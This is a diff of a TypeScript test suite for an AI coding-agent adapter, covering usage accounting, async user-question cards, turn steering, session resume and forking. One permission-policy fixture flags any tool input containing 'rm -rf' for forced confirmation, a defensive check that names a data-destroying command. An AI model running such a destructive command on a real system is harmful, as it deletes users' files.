+        expect.objectContaining({ id: expect.stringMatching(/^codex:/), inputTokens: 60, outputTokens: 20, cacheReadTokens: 20 }),
+      ],
+    });
+    const doneStatus = [...events].reverse().find(
+      (e) => e.type === 'status' && (e.data as { isRunning?: boolean }).isRunning === false,
+    );
+    expect((doneStatus?.data as { contextTokens?: number }).contextTokens).toBe(80);
+    expect((done?.data as { requestUsage?: { models: unknown[] } }).requestUsage?.models).toEqual(
+      expect.arrayContaining([
+        expect.objectContaining({ model: 'gpt-5.4', inputTokens: 180, outputTokens: 60, cacheReadTokens: 60 }),
+        expect.objectContaining({ model: 'gpt-5.3-codex-spark', inputTokens: 300, outputTokens: 100, cacheReadTokens: 100 }),
+      ]),
+    );
+
+    handlers.tokenUsageUpdated({
+      threadId: 'start-thread-id',
+      turnId: 'turn-ooo',
+      tokenUsage: {
+        total: { totalTokens: 400, inputTokens: 320, cachedInputTokens: 80, outputTokens: 80, reasoningOutputTokens: 20 },
+        last: { totalTokens: 100, inputTokens: 80, cachedInputTokens: 20, outputTokens: 20, reasoningOutputTokens: 5 },
+      },
+    });
+
+    handlers.turnStarted({ threadId: 'start-thread-id', turn: { id: 'turn-err' } });
+    handlers.tokenUsageUpdated({
+      threadId: 'start-thread-id',
+      turnId: 'turn-err',
+      tokenUsage: {
+        total: { totalTokens: 550, inputTokens: 440, cachedInputTokens: 100, outputTokens: 110, reasoningOutputTokens: 25 },
+        last: { totalTokens: 150, inputTokens: 120, cachedInputTokens: 20, outputTokens: 30, reasoningOutputTokens: 5 },
+      },
+    });
+    handlers.error({
+      threadId: 'start-thread-id',
+      turnId: 'turn-err',
+      willRetry: false,
+      error: { message: 'upstream crashed' },
+    });
+
+    const compactPromise = handle.compactSession!();
+    handlers.turnStarted({ threadId: 'start-thread-id', turn: { id: 'turn-compact' } });
+    handlers.tokenUsageUpdated({
+      threadId: 'start-thread-id',
+      turnId: 'turn-compact',
+      tokenUsage: {
+        total: { totalTokens: 700, inputTokens: 560, cachedInputTokens: 120, outputTokens: 140, reasoningOutputTokens: 30 },
+        last: { totalTokens: 150, inputTokens: 120, cachedInputTokens: 20, outputTokens: 30, reasoningOutputTokens: 5 },
+      },
+    });
+    handlers.tokenUsageUpdated({
+      threadId: 'start-thread-id',
+      turnId: 'turn-compact',
+      tokenUsage: {
+        total: { totalTokens: 700, inputTokens: 560, cachedInputTokens: 120, outputTokens: 140, reasoningOutputTokens: 30 },
+        last: { totalTokens: 25, inputTokens: 0, cachedInputTokens: 0, outputTokens: 0, reasoningOutputTokens: 0 },
+      },
+    });
+    handlers.turnCompleted({
+      threadId: 'start-thread-id',
+      turn: { id: 'turn-compact', status: 'completed' },
+    });
+    await compactPromise;
+
+    await waitForExpectation(() => {
+      const receipts = events.filter(
+        (e) => e.type === 'account_usage' && (e.data as { type?: string }).type === 'codex/usage_receipt',
+      );
+      expect(receipts).toHaveLength(3);
+    });
+    const receipts = events.filter(
+      (e) => e.type === 'account_usage' && (e.data as { type?: string }).type === 'codex/usage_receipt',
+    );
+    const subagentReceipts = receipts.filter((e) => (e.data as { isSubagent?: boolean }).isSubagent === true);
+    expect(subagentReceipts).toHaveLength(1);
+    expect((subagentReceipts[0]?.data as { usage?: unknown }).usage).toMatchObject({
+      execution: expect.objectContaining({ model: 'gpt-5.3-codex-spark' }),
+      promptTokens: 300,
+      completionTokens: 100,
+      cachedTokens: 100,
+    });
+    const terminalErr = events.find(
+      (e) => e.type === 'error' && (e.data as { message?: string }).message?.includes('upstream crashed'),
+    );
+    expect((terminalErr?.data as { usage?: unknown }).usage).toMatchObject({
+      promptTokens: 100,
+      completionTokens: 30,
+      cachedTokens: 20,
+    });
+    const sumTokens = (u: { promptTokens: number; completionTokens: number; cachedTokens: number }) =>
+      u.promptTokens + u.completionTokens + u.cachedTokens;
+    const receiptTokens = receipts.reduce(
+      (sum, e) => sum + sumTokens((e.data as { usage: { promptTokens: number; completionTokens: number; cachedTokens: number } }).usage),
+      0,
+    );
+    const doneTokens = sumTokens((done?.data as { usage: { promptTokens: number; completionTokens: number; cachedTokens: number } }).usage);
+    const errorTokens = sumTokens((terminalErr?.data as { usage: { promptTokens: number; completionTokens: number; cachedTokens: number } }).usage);
+    expect(doneTokens).toBe(300);
+    expect(errorTokens).toBe(150);
+    expect(receiptTokens).toBe(750);
+    expect(doneTokens + errorTokens + receiptTokens).toBe(1_200);
+    expect(events.filter((e) => e.type === 'done')).toHaveLength(1);
     await handle.close();
   });
 
@@ -20348,7 +21817,15 @@ describe('CodexAgent MCP thread context hooks', () => {
       }],
     }, { requestId: 'req-native-descendant' });
 
-    expect(result).toEqual({ answers: {} });
+    expect(result).toEqual({
+      answers: {
+        direction: {
+          answers: [
+            '[System — not a user answer] User questions are only available to the root agent. Report the question to the parent agent, which can decide whether to ask the user.',
+          ],
+        },
+      },
+    });
     expect(resolveInteraction).not.toHaveBeenCalled();
     await handle.close();
   });
@@ -20476,8 +21953,6 @@ describe('CodexAgent MCP thread context hooks', () => {
   });
 
   it.each(['native', 'dynamic'] as const)('isolates two %s questions with RPC id 0 across connections', async (kind) => {
-    // Model Desktop's shared request registry. Each Host may independently
-    // start numbering at zero; answering B must leave A available after done.
     const registry = new Map<string, (decision: InteractionDecision) => void>();
     const fixtures = await Promise.all(['first', 'second'].map(async (connectionId) => {
       const agent = new CodexAgent(createDeps());
@@ -20527,10 +22002,6 @@ describe('CodexAgent MCP thread context hooks', () => {
     }
   });
 
-  // Regression: 2026-10-29 Telegram reply finished but its cancelled question
-  // retained the product boundary. Existing cancellation coverage only checked
-  // the RPC/UI response, not completion while the UI resolver was still pending.
-  // Unit: real adapter handlers, cancellation followed immediately by completion.
   it.each(['native', 'dynamic'] as const)('finishes after a server-cancelled %s question without waiting for the UI', async (kind) => {
     const agent = new CodexAgent(createDeps());
     let turnSeq = 0;
@@ -20567,7 +22038,6 @@ describe('CodexAgent MCP thread context hooks', () => {
       expect(events.some((event) => event.type === 'text'
         && JSON.stringify(event.data).includes('The estimate is ready.'))).toBe(true);
 
-      // A delayed UI answer cannot revive the cancelled question or send a new turn.
       decision.resolve({ kind: 'ask_user_question', answers: { 'Choose?': 'Late answer' } });
       await new Promise((resolve) => setTimeout(resolve, 0));
       expect(askUserTurnStartCalls(host)).toHaveLength(1);
@@ -20983,277 +22453,29 @@ describe('CodexAgent MCP thread context hooks', () => {
     return { host, handle, handlers, params, decision, resolver, events };
   }
 
-  it.each([
-    { label: 'skip', answers: {} },
-    { label: 'empty text', answers: { 'Proceed?': '' } },
-    { label: 'whitespace', answers: { 'Proceed?': ' \n\t' } },
-    { label: 'empty selections', answers: { 'Proceed?': '[]' } },
-    { label: 'blank selections', answers: { 'Proceed?': '[" "]' } },
-    { label: 'unrelated answer', answers: { 'Another question?': 'Yes' } },
-    { label: 'dismissed answer', answers: { 'Proceed?': 'Yes' }, dismissed: true },
-    { label: 'resolver failure', answers: {}, reject: true },
-  ] as Array<{ label: string; answers: Record<string, string>; dismissed?: boolean; reject?: boolean }>)('does not deliver or retain an async continuation for $label', async ({ answers, dismissed, reject }) => {
-    const s = await runningAsyncQuestion();
-    try {
-      if (reject) s.decision.reject(new Error('resolver unavailable'));
-      else s.decision.resolve({ kind: 'ask_user_question', answers, ...(dismissed ? { dismissed } : {}) });
-      await new Promise((resolve) => setTimeout(resolve, 0));
-      expect(s.host.request.mock.calls.filter(([method]) => method === Method.TurnSteer)).toHaveLength(0);
-      expect(s.handle.isTurnRunning?.()).toBe(true);
-      expect(s.events.filter((event) => event.type === 'done')).toHaveLength(0);
-      s.handlers.turnCompleted?.({ threadId: s.params.threadId,
-        turn: { id: s.params.turnId, status: 'completed' } });
-      await vi.waitFor(() => expect(s.handle.isTurnRunning?.()).toBe(false));
-      await vi.waitFor(() => expect(s.events.filter((event) => event.type === 'done')).toHaveLength(1));
-      expect(s.events.find((event) => event.type === 'done')?.turnContinuationId).toBeUndefined();
-      expect(s.events.filter((event) => event.type === 'interaction_dismissed')).toHaveLength(0);
-      expect(askUserTurnStartCalls(s.host)).toHaveLength(1);
-    } finally { await s.handle.close(); }
-  });
-
-  it('delivers a partially answered async batch once', async () => {
-    const s = await runningAsyncQuestion();
-    const partial = deferred<InteractionDecision>();
-    try {
-      s.resolver.mockImplementationOnce(async () => partial.promise);
-      const next = { ...s.params, item: { ...asyncQuestionItem, id: 'partial-question',
-        questions: [{ title: 'Optional detail?' }, { title: 'Next action?' }] } };
-      s.handlers.itemCompleted?.(next);
-      partial.resolve({ kind: 'ask_user_question', answers: { 'Optional detail?': '', 'Next action?': 'Run tests' } });
-      await vi.waitFor(() => expect(s.host.request.mock.calls.filter(([method]) => method === Method.TurnSteer)).toHaveLength(1));
-      expect(s.host.request.mock.calls.find(([method]) => method === Method.TurnSteer)?.[1]).toMatchObject({
-        expectedTurnId: s.params.turnId, input: [{ text: expect.stringContaining('"answer":"Run tests"') }],
-      });
-      s.handlers.itemCompleted?.(next);
-      expect(s.resolver).toHaveBeenCalledTimes(2);
-      s.handlers.turnCompleted?.({ threadId: s.params.threadId,
-        turn: { id: s.params.turnId, status: 'completed' } });
-      await vi.waitFor(() => expect(s.handle.isTurnRunning?.()).toBe(false));
-      expect(askUserTurnStartCalls(s.host)).toHaveLength(1);
-    } finally { await s.handle.close(); }
-  });
-
-  it.each((['pending', 'answered', 'dismissed'] as const).flatMap((state) =>
-    ['Proceed?', 'Continue testing?'].map((question) => ({ state, question })),
-  ))('keeps only the latest async card for "$question" when the first is $state', async ({ state, question }) => {
-    const s = await runningAsyncQuestion();
-    const second = deferred<InteractionDecision>();
-    const steerCalls = () => s.host.request.mock.calls.filter(([method]) => method === Method.TurnSteer);
-    try {
-      if (state !== 'pending') {
-        s.decision.resolve({ kind: 'ask_user_question', answers: state === 'answered' ? { 'Proceed?': 'Yes' } : {},
-          ...(state === 'dismissed' ? { dismissed: true } : {}) });
-        if (state === 'answered') await vi.waitFor(() => expect(steerCalls()).toHaveLength(1));
-        await new Promise((resolve) => setTimeout(resolve, 0));
-      }
-      s.resolver.mockImplementationOnce(async () => second.promise);
-      const next = { ...s.params, item: { ...asyncQuestionItem, id: 'async-question-2',
-        questions: [{ title: question, options: ['Yes', 'No'] }] } };
-      s.handlers.itemCompleted?.(next);
-      s.handlers.itemCompleted?.(next);
-      s.handlers.itemCompleted?.(s.params);
-      expect(s.resolver).toHaveBeenCalledTimes(2);
-      expect(s.resolver.mock.calls[1][0].requestId).not.toBe(s.resolver.mock.calls[0][0].requestId);
-      await new Promise((resolve) => setTimeout(resolve, 0));
-      expect(s.events.filter((event) => event.type === 'interaction_dismissed')).toEqual(state === 'pending' ? [{
-        type: 'interaction_dismissed', source: 'codex',
-        data: { requestId: s.resolver.mock.calls[0][0].requestId, reason: 'superseded', resolvedAs: 'deny' },
-      }] : []);
-      // Even before the turn ends, a late response to the replaced card cannot
-      // steer the model or remove the current card.
-      s.decision.resolve({ kind: 'ask_user_question', answers: { 'Proceed?': 'Yes' } });
-      await new Promise((resolve) => setTimeout(resolve, 0));
-      expect(steerCalls()).toHaveLength(state === 'answered' ? 1 : 0);
-      second.resolve({ kind: 'ask_user_question', answers: { [question]: 'No' } });
-      await vi.waitFor(() => expect(steerCalls()).toHaveLength(state === 'answered' ? 2 : 1));
-      expect(steerCalls().at(-1)?.[1]).toMatchObject({ input: [{ text: expect.stringContaining('"answer":"No"') }] });
-      s.handlers.turnCompleted?.({ threadId: s.params.threadId,
-        turn: { id: s.params.turnId, status: 'completed' } });
-      await vi.waitFor(() => expect(s.handle.isTurnRunning?.()).toBe(false));
-      await new Promise((resolve) => setTimeout(resolve, 0));
-      expect(s.events.filter((event) => event.type === 'interaction_dismissed')).toHaveLength(state === 'pending' ? 1 : 0);
-      expect(steerCalls()).toHaveLength(state === 'answered' ? 2 : 1);
-      expect(askUserTurnStartCalls(s.host)).toHaveLength(1);
-    } finally { await s.handle.close(); }
-  });
-
-  it.each(['completed', 'failed', 'stop', 'close'] as const)('expires only the latest unanswered async card on %s after replacement', async (outcome) => {
-    const s = await runningAsyncQuestion();
-    const second = deferred<InteractionDecision>();
-    try {
-      s.resolver.mockImplementationOnce(async () => second.promise);
-      const next = { ...s.params, item: { ...asyncQuestionItem, id: 'async-question-2' } };
-      s.handlers.itemCompleted?.(next);
-      // Replayed lifecycle events cannot bring the replaced card back.
-      s.handlers.itemCompleted?.(s.params);
-      expect(s.resolver).toHaveBeenCalledTimes(2);
-      if (outcome === 'stop') await s.handle.abort();
-      else if (outcome === 'close') await s.handle.close();
-      else s.handlers.turnCompleted?.({ threadId: s.params.threadId,
-        turn: { id: s.params.turnId, status: outcome } });
-      await vi.waitFor(() => expect(s.events.filter((event) => event.type === 'interaction_dismissed')).toHaveLength(2));
-      expect(s.events.filter((event) => event.type === 'interaction_dismissed').map((event) => event.data)).toEqual([
-        { requestId: s.resolver.mock.calls[0][0].requestId, reason: 'superseded', resolvedAs: 'deny' },
-        { requestId: s.resolver.mock.calls[1][0].requestId, reason: expect.any(String), resolvedAs: 'deny' },
-      ]);
-      s.decision.resolve({ kind: 'ask_user_question', answers: { 'Proceed?': 'Yes' } });
-      second.resolve({ kind: 'ask_user_question', answers: { 'Proceed?': 'No' } });
-      await new Promise((resolve) => setTimeout(resolve, 0));
-      expect(s.host.request.mock.calls.filter(([method]) => method === Method.TurnSteer)).toHaveLength(0);
-      expect(askUserTurnStartCalls(s.host)).toHaveLength(1);
-    } finally { await s.handle.close(); }
-  });
-
-  it.each(['completed', 'failed', 'stop'] as const)('does not expire an answered async card when %s occurs inside steer dispatch', async (outcome) => {
-    let terminate!: () => void;
-    const s = await runningAsyncQuestion(async () => { terminate(); return {}; });
-    try {
-      terminate = () => {
-        if (outcome === 'stop') void s.handle.abort();
-        else s.handlers.turnCompleted?.({ threadId: s.params.threadId,
-          turn: { id: s.params.turnId, status: outcome } });
-      };
-      s.decision.resolve({ kind: 'ask_user_question', answers: { 'Proceed?': 'Yes' } });
-      await vi.waitFor(() => expect(s.host.request.mock.calls.some(([method]) => method === Method.TurnSteer)).toBe(true));
-      await new Promise((resolve) => setTimeout(resolve, 0));
-      expect(s.events.filter((event) => event.type === 'interaction_dismissed')).toEqual([]);
-    } finally { await s.handle.close(); }
-  });
-
-  it.each(['pending', 'answered'] as const)('does not join a synchronous tool to a %s async answer', async (state) => {
-    const s = await runningAsyncQuestion();
-    const syncDecision = deferred<InteractionDecision>();
-    const syncResolver = vi.fn(async () => syncDecision.promise);
-    try {
-      if (state === 'answered') {
-        s.decision.resolve({ kind: 'ask_user_question', answers: { 'Proceed?': 'Yes' } });
-        await vi.waitFor(() => expect(s.host.request.mock.calls.filter(([method]) => method === Method.TurnSteer)).toHaveLength(1));
-      }
-      s.handle.setInteractionResolver(syncResolver);
-      const sync = s.handlers.requestUserInput!({
-        threadId: s.params.threadId, turnId: s.params.turnId, itemId: 'sync-item',
-        questions: [{ id: 'sync-choice', header: '', question: 'Proceed?', isOther: true,
-          options: [{ label: 'Yes', description: null }, { label: 'No', description: null }] }],
-      }, { requestId: 561 });
-      await vi.waitFor(() => expect(syncResolver).toHaveBeenCalledOnce());
-      // Another optional question cannot cover the blocking card.
-      s.handlers.itemCompleted?.({ ...s.params, item: { ...asyncQuestionItem, id: 'async-later' } });
-      expect(syncResolver).toHaveBeenCalledOnce();
-      s.decision.resolve({ kind: 'ask_user_question', answers: { 'Proceed?': 'Yes' } });
-      syncDecision.resolve({ kind: 'ask_user_question', answers: { 'Proceed?': 'No' } });
-      await expect(sync).resolves.toEqual({ answers: { 'sync-choice': { answers: ['No'] } } });
-      expect(s.host.request.mock.calls.filter(([method]) => method === Method.TurnSteer)).toHaveLength(state === 'answered' ? 1 : 0);
-      s.handlers.turnCompleted?.({ threadId: s.params.threadId,
-        turn: { id: s.params.turnId, status: 'completed' } });
-      await vi.waitFor(() => expect(s.handle.isTurnRunning?.()).toBe(false));
-    } finally { await s.handle.close(); }
-  });
-
-  it('shows an async question once through the existing card and steers its answer without waiting for turn completion', async () => {
+  it('shows one card without fallback prose, and delegates async lifetime to Session', async () => {
     const { host, handle, handlers, params, decision, resolver, events } = await runningAsyncQuestion();
     expect(resolver.mock.calls[0]?.[0]).toMatchObject({ kind: 'ask_user_question', delivery: 'async', questions: [{
       question: 'Proceed?', options: [{ label: 'Yes' }, { label: 'No' }],
     }] });
     handlers.itemCompleted?.(params);
     expect(resolver).toHaveBeenCalledOnce();
-    decision.resolve({ kind: 'ask_user_question', answers: { 'Proceed?': 'Yes' } });
-    await vi.waitFor(() => expect(host.request.mock.calls.filter(([method]) => method === Method.TurnSteer)).toHaveLength(1));
-    const [, input] = host.request.mock.calls.find(([method]) => method === Method.TurnSteer)!;
-    expect(input).toMatchObject({ expectedTurnId: 'async-turn-1', input: [{ text: expect.stringContaining('<send_user_message_question_reply>') }] });
-    handlers.itemCompleted?.(params);
-    expect(resolver).toHaveBeenCalledOnce();
-    expect(events.filter((event) => event.type === 'text')).toMatchObject([{ data: { text: asyncQuestionItem.text } }]);
-    expect(askUserTurnStartCalls(host)).toHaveLength(1);
+    handlers.itemCompleted?.({ ...params, item: { ...asyncQuestionItem, id: 'async-question-2' } });
+    expect(resolver).toHaveBeenCalledTimes(2);
     handlers.turnCompleted?.({ threadId: params.threadId, turn: { id: params.turnId, status: 'completed' } });
-    await waitForExpectation(() => expect(handle.isTurnRunning?.()).toBe(false));
-    await waitForExpectation(() => expect(events.filter((event) => event.type === 'done' && event.turnContinuationId === undefined)).toHaveLength(1));
-    await handle.close();
-  });
-
-  it.each(['accepted', 'rejected'] as const)('handles an async answer whose steer is %s after the original turn finishes', async (outcome) => {
-    const ack = deferred<unknown>();
-    const { host, handle, handlers, params, decision, events } = await runningAsyncQuestion(() => ack.promise);
-    decision.resolve({ kind: 'ask_user_question', answers: { 'Proceed?': 'Yes' } });
-    await vi.waitFor(() => expect(host.request.mock.calls.some(([method]) => method === Method.TurnSteer)).toBe(true));
-    handlers.turnCompleted?.({ threadId: params.threadId, turn: { id: params.turnId, status: 'completed' } });
-    expect(handle.isTurnRunning?.()).toBe(true);
-    if (outcome === 'accepted') ack.resolve({});
-    else ack.reject(Object.assign(new Error('codex app-server turn/steer error -32602: no active turn to steer'), { code: -32602 }));
-    if (outcome === 'rejected') {
-      await vi.waitFor(() => expect(askUserTurnStartCalls(host)).toHaveLength(2));
-      handlers.turnCompleted?.({ threadId: params.threadId, turn: { id: 'async-turn-2', status: 'completed' } });
-    }
-    await waitForExpectation(() => expect(handle.isTurnRunning?.()).toBe(false));
-    expect(askUserTurnStartCalls(host)).toHaveLength(outcome === 'accepted' ? 1 : 2);
-    await waitForExpectation(() => expect(events.filter((event) => event.type === 'done' && event.turnContinuationId === undefined)).toHaveLength(1));
-    await handle.close();
-  });
-
-  it('does not replay an async answer when steer delivery is uncertain', async () => {
-    const { host, handle, handlers, params, decision, events } = await runningAsyncQuestion(async () => {
-      throw new Error('connection lost after dispatch');
-    });
-    decision.resolve({ kind: 'ask_user_question', answers: { 'Proceed?': 'Yes' } });
-    await waitForExpectation(() => expect(events.some((event) => event.type === 'error' && event.data.isTerminal === false)).toBe(true));
-    expect(handle.isTurnRunning?.()).toBe(true);
-    expect(events.filter((event) => event.type === 'done')).toHaveLength(0);
-    handlers.turnCompleted?.({ threadId: params.threadId, turn: { id: params.turnId, status: 'completed' } });
-    await waitForExpectation(() => expect(handle.isTurnRunning?.()).toBe(false));
-    expect(askUserTurnStartCalls(host)).toHaveLength(1);
-    await handle.close();
-  });
-
-  it.each(['stop', 'failed', 'close'] as const)('ignores an async answer after %s', async (action) => {
-    const { host, handle, handlers, params, decision } = await runningAsyncQuestion();
-    if (action === 'stop') await handle.abort();
-    if (action === 'close') await handle.close();
-    if (action === 'failed') handlers.turnCompleted?.({ threadId: params.threadId, turn: { id: params.turnId, status: 'failed' } });
-    decision.resolve({ kind: 'ask_user_question', answers: { 'Proceed?': 'Yes' } });
+    await waitForExpectation(() => expect(events.some((event) => event.type === 'done')).toBe(true));
+    expect(events.filter((event) => event.type === 'interaction_dismissed')).toEqual([]);
+    expect(events.filter((event) => event.type === 'text')).toEqual([]);
+    decision.resolve({ kind: 'ask_user_question', answers: {}, dismissed: true });
     await new Promise((resolve) => setTimeout(resolve, 0));
     expect(host.request.mock.calls.filter(([method]) => method === Method.TurnSteer)).toHaveLength(0);
     expect(askUserTurnStartCalls(host)).toHaveLength(1);
-    await handle.close();
-  });
-
-  it.each([1, 2])('expires all %i unanswered async cards before completing the task and ignores late answers', async (count) => {
-    const { host, handle, handlers, params, decision, resolver, events } = await runningAsyncQuestion();
-    const lastDecision = deferred<InteractionDecision>();
-    if (count === 2) {
-      handle.setInteractionResolver(async () => lastDecision.promise);
-      handlers.itemCompleted?.({ ...params, item: { ...asyncQuestionItem, id: 'async-question-2',
-        questions: [{ title: 'Last question?', options: null }] } });
-    }
-    handlers.itemCompleted?.({ ...params, item: { type: 'agentMessage', id: 'final',
+    await handle.send({ type: 'user', content: 'New work' });
+    handlers.itemCompleted?.({ threadId: params.threadId, turnId: 'async-turn-2', item: { type: 'agentMessage', id: 'final',
       phase: 'final_answer', text: 'Independent work completed.' } });
-    handlers.turnCompleted?.({ threadId: params.threadId, turn: { id: params.turnId, status: 'completed' } });
-    await waitForExpectation(() => expect(events.filter((event) => event.type === 'done')).toHaveLength(1));
-    const doneIndex = events.findIndex((event) => event.type === 'done');
-    expect(events[doneIndex]?.turnContinuationId).toBeUndefined();
-    expect(handle.isTurnRunning?.()).toBe(false);
-    const dismissed = events.filter((event) => event.type === 'interaction_dismissed');
-    expect(dismissed).toHaveLength(count);
-    expect(dismissed.map((event) => event.data.reason)).toEqual(
-      count === 2 ? ['superseded', 'turn_completed'] : ['turn_completed'],
-    );
-    for (const event of dismissed) {
-      expect(events.indexOf(event)).toBeLessThan(doneIndex);
-    }
-    expect(events.some((event) => event.type === 'text'
-      && JSON.stringify(event.data).includes('Independent work completed.'))).toBe(true);
-    expect(events.some((event) => event.type === 'error')).toBe(false);
-    // Neither a repeated completion nor a late item may revive an expired card.
-    handlers.turnCompleted?.({ threadId: params.threadId, turn: { id: params.turnId, status: 'completed' } });
-    handlers.itemCompleted?.(params);
-    expect(resolver).toHaveBeenCalledOnce();
-    decision.resolve({ kind: 'ask_user_question', answers: { 'Proceed?': 'stale' } });
-    lastDecision.resolve({ kind: 'ask_user_question', answers: { 'Last question?': 'free-form answer' } });
-    await new Promise((resolve) => setTimeout(resolve, 0));
-    expect(host.request.mock.calls.filter(([method]) => method === Method.TurnSteer)).toHaveLength(0);
-    expect(askUserTurnStartCalls(host)).toHaveLength(1);
-    expect(events.filter((event) => event.type === 'done')).toHaveLength(1);
-    // The user can still start ordinary new work after the expired questions.
-    await handle.send({ type: 'user', content: 'A new task' });
-    expect(askUserTurnStartCalls(host)).toHaveLength(2);
+    await waitForExpectation(() => expect(events.filter((event) => event.type === 'text')).toMatchObject([
+      { data: { text: 'Independent work completed.' } },
+    ]));
     await handle.close();
   });
 
@@ -21284,7 +22506,6 @@ describe('CodexAgent MCP thread context hooks', () => {
       void handlers.dynamicToolCall?.({ ...base, callId: 'ask-1', namespace: 'cindy', tool: 'ask_user_question',
         arguments: { questions: [{ question: 'Proceed?', options: [{ label: 'Yes' }] }] } }, { requestId: 0 });
     }
-    // Independent progress remains visible while the answer is pending.
     handlers.itemCompleted?.({ ...base,
       item: { type: 'agentMessage', id: 'progress-1', text: 'Existing tests checked.', phase: 'commentary' } });
     handlers.turnCompleted?.({ threadId: base.threadId, turn: { id: base.turnId, status: 'completed' } });
@@ -21307,7 +22528,6 @@ describe('CodexAgent MCP thread context hooks', () => {
     handlers.turnCompleted?.({ threadId: 'start-thread-id', turn: { id: 'human-turn-2', status: 'completed' } });
     await waitForExpectation(() => expect(events.filter((event) => event.type === 'done' && event.turnContinuationId === undefined)).toHaveLength(1));
     expect(handle.isTurnRunning?.()).toBe(false);
-    // Duplicate provider completion cannot generate a second product terminal.
     handlers.turnCompleted?.({ threadId: 'start-thread-id', turn: { id: 'human-turn-2', status: 'completed' } });
     await new Promise((resolve) => setTimeout(resolve, 0));
     expect(events.filter((event) => event.type === 'done' && event.turnContinuationId === undefined)).toHaveLength(1);
@@ -22099,8 +23319,6 @@ describe('CodexAgent yield continuation', () => {
       confirmationSurface: 'desktop',
       forceConfirmToolCall: (_toolName, input) => JSON.stringify(input).includes('rm -rf'),
     };
-    // The fake notification exercises continuation policy even though a real
-    // text-only tool would have been denied before producing this output.
     await handle.send({ type: 'user', content: 'run typecheck' }, { turnPermissionPolicy: policy, toolsDisabled });
     if (fullAccess) await handle.setPermissionMode!('bypassPermissions');
     const resumesBeforeContinuation = host.request.mock.calls.filter(([method]) => method === Method.ThreadResume).length;
@@ -23776,8 +24994,6 @@ describe('CodexAgent yield continuation', () => {
       expect(yieldTurnStartCalls(host)).toHaveLength(1);
     });
     expect(handle.isTurnRunning?.()).toBe(true);
-    // 原 turn 已落墓碑: 非 transport 的 turn-1 error 会被 stale guard 丢掉。
-    // 必须打到续段 turn, 才能覆盖「只在 transport 路径结算 claim」的旧修法。
     handlers.error({
       threadId: 'start-thread-id',
       turnId: 'turn-2',
@@ -24396,8 +25612,6 @@ describe('CodexAgent steer', () => {
   });
 
   it('injects the message into the active turn via turn/steer without interrupting', async () => {
-    // 同轮注入(2026-07-12 统一):steer 只发 turn/steer,不 interrupt、不另起
-    // follow-up turn,当前 turn 继续跑。
     const agent = new CodexAgent(createDeps());
     const host = installFakeHost(agent, (method) => {
       if (method === Method.TurnSteer) return { turnId: 'turn-to-steer' };
@@ -24450,8 +25664,6 @@ describe('CodexAgent steer', () => {
   });
 
   it('propagates a server-side no-active-turn rejection for the normal-send fallback', async () => {
-    // expectedTurnId 撞上 server 端已结束的 turn 时, server 报 no active turn to
-    // steer;错误原样上抛, coordinator 按 NO_ACTIVE_TURN fallback 成普通派发。
     const agent = new CodexAgent(createDeps());
     const host = installFakeHost(agent, (method) => {
       if (method === Method.TurnSteer) {
@@ -24523,10 +25735,6 @@ describe('CodexAgent steer', () => {
   });
 
   it('resolves as delivered when the turn ends before the steer acknowledgement arrives', async () => {
-    // review #939 第二轮 P1: ack 与 turn 终态乱序——server 已确认接受注入,消息
-    // 已进 rollout,必须按**已投递**成功返回;抛 NO_ACTIVE_TURN 会让 coordinator
-    // fallback 重发同一条消息,模型消费两次。turn 已死的收口由 coordinator 侧
-    // 自查 isTurnRunning 合成(见 coordinator 用例)。
     const agent = new CodexAgent(createDeps());
     const ack = deferred<{ turnId: string }>();
     const host = installFakeHost(agent, (method) => {
@@ -24609,9 +25817,6 @@ describe('CodexAgent steer', () => {
   });
 
   it('rejects instead of hanging forever when turn/steer is never acknowledged', async () => {
-    // app-server 卡死不回 turn/steer 的 ack 时, steer promise 必须有界 settle ——
-    // 否则上层 coordinator 的 steering marker 永久残留, 后续所有插话点击被静默
-    // 吞掉 (2026-06 "插话没反应" 反馈的根因之一)。
     const agent = new CodexAgent(createDeps());
     const lateAck = deferred<{ turnId: string }>();
     const host = installFakeHost(agent, (method) => {
@@ -24646,8 +25851,6 @@ describe('CodexAgent steer', () => {
       await vi.advanceTimersByTimeAsync(10_000);
       await assertion;
       expect(host.request.mock.calls.filter(([method]) => method === Method.TurnStart)).toHaveLength(0);
-      // 迟到 ack(review #939 P1 观察路径):late-resolution 观察器吞掉迟到结果并
-      // 留 warn,不产生 unhandled rejection——冒烟:resolve 后测试正常结束即通过。
       lateAck.resolve({ turnId: 'turn-to-steer' });
       await Promise.resolve();
       await Promise.resolve();
@@ -24707,6 +25910,19 @@ describe('CodexAgent resume preparation', () => {
 
     expect(host.request.mock.calls.filter(([method]) => method === Method.ThreadResume)).toHaveLength(1);
     expect(host.request.mock.calls.filter(([method]) => method === Method.ThreadStart)).toHaveLength(0);
+  });
+
+  it.each([resumeSessionId, '<failed>'])('refuses empty history for strict resume %s', async (nativeId) => {
+    const agent = new CodexAgent(createDeps());
+    const host = installFakeHost(agent, (method) => {
+      if (method === Method.ThreadResume) throw exactNoRolloutError();
+      return undefined;
+    });
+    await expect(agent.startSession({ sessionId: 'strict-history', model: 'gpt-5.4',
+      workingDir: '/repo', resumeSessionId: nativeId,
+      vendorOptions: { _cindyRequireNativeResume: true },
+    })).rejects.toThrow(nativeId === '<failed>' ? 'valid Codex thread id' : 'Failed to resume Codex thread');
+    expect(host.request.mock.calls.some(([method]) => method === Method.ThreadStart)).toBe(false);
   });
 
   it('falls back to thread/start only when resume proves the thread has no rollout', async () => {
@@ -24799,7 +26015,6 @@ describe('CodexAgent resume preparation', () => {
       expect(starts.map(([, params]) => (params as { model: string }).model)).toEqual(['gpt-5.6-sol', 'gpt-5.6-luna', 'gpt-6-astra']);
       for (const [, params] of starts) expect(params).toMatchObject({ cwd: root, developerInstructions: expect.stringContaining('STABLE TEAMMATE SOUL') });
       expect(host.request.mock.calls.filter(([method]) => method === Method.ThreadResume)).toHaveLength(2);
-      // Verify missing native metadata in the original home before each resume fallback.
       expect(host.request.mock.calls.filter(([method]) => method === 'thread/read')).toHaveLength(2);
       expect(host.request.mock.calls.filter(([method]) => method === Method.TurnStart)).toHaveLength(0);
       await handle!.send({ type: 'user', content: 'First user message' }, { throwOnStartFailure: true });
@@ -25003,11 +26218,6 @@ describe('CodexAgent native fork anchor events', () => {
 });
 
 describe('CodexAgent.forkSdkSession', () => {
-  // Review #6563: exercise createHost/spawn configuration, which a mocked getHost
-  // bypasses. A shared subscription needs the same scoped proxy as a guest turn.
-  // The fake mirrors Desktop's guest gate (maker-host prepareCodexExtraSpawnConfig): a shared-provider
-  // host also needs a guest session. Forks used to omit it, so every Codex fork through a shared
-  // provider failed with "requires its own session-bound scoped proxy".
